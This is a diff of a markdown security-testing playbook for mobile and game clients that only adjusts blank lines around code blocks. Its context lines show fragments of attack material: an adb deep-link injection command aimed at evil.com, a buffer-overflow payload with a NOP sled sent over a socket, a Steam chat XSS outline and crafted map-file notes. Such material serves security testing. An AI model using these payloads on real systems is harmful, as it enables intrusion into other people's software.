@@ -32,6 +32,7 @@ grep -r "addJavascriptInterface\|@JavascriptInterface" /tmp/apk/ --include="*.sm
 ```
 
 **Deep link injection testing:**
+
 ```bash
 # Test exported activities
 adb shell am start -a android.intent.action.VIEW -d "myapp://evil.com/path" com.target.app
@@ -91,6 +92,7 @@ grep -r "eval(\|Function(\|child_process\|require(" /tmp/app/ --include="*.js" |
 4 reports in the top 100 targeted game/desktop clients for RCE.
 
 **Buffer overflow in server info parsing:**
+
 ```python
 # Craft oversized server info response
 payload = b"A" * 1024 + b"\x90" * 100  # NOP sled
@@ -104,6 +106,7 @@ s.send(payload)
 ```
 
 **XSS in game chat (proven pattern):**
+
 ```javascript
 // Steam chat client renders HTML
 // Inject via chat message
@@ -114,6 +117,7 @@ s.send(payload)
 ```
 
 **Malformed data file parsing:**
+
 ```python
 # Craft malicious NAV/map file
 # Overflow in file parser → code execution
@@ -219,7 +223,6 @@ rce_potential: true | false
 ```
 
 ## Rules
-
 
 - Always extract and decompile apps before testing — don't guess
 - Check both current code AND git history for secrets in compiled apps
